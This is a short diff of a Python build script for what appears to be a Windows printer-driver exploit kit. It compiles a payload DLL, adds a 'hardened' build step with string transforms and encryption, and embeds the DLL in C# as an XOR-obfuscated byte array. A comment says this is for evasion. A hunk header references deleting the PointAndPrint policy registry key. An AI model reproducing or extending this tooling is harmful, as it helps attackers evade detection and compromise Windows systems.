@@ -37,13 +37,13 @@ reg delete "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PointAndPrint" 
 
 
 def compile():
-    payload_c = os.path.join(HERE, 'payload', 'payload.c')
     payload_dll = os.path.join(HERE, 'payload', 'payload.dll')
     payload_cs = os.path.join(HERE, 'Payload.cs')
     drivers_dir = os.path.join(HERE, 'drivers')
     lexmark_cab = os.path.join(drivers_dir, 'LMUD1o40.cab')
-    # 1. build the native payload DLL (MinGW)
-    subprocess.run(['x86_64-w64-mingw32-gcc', '-shared', '-o', payload_dll, payload_c, '-s'], check=True)
+    # 1. build the hardened payload DLL (string transform + MinGW + .dat2 encryption)
+    import payload_build
+    payload_build.build()
     # 2. embed it as a C# byte array, XOR-obfuscated (evasion: no plaintext DLL on disk)
     data = open(payload_dll, 'rb').read()
     key = 0x3C
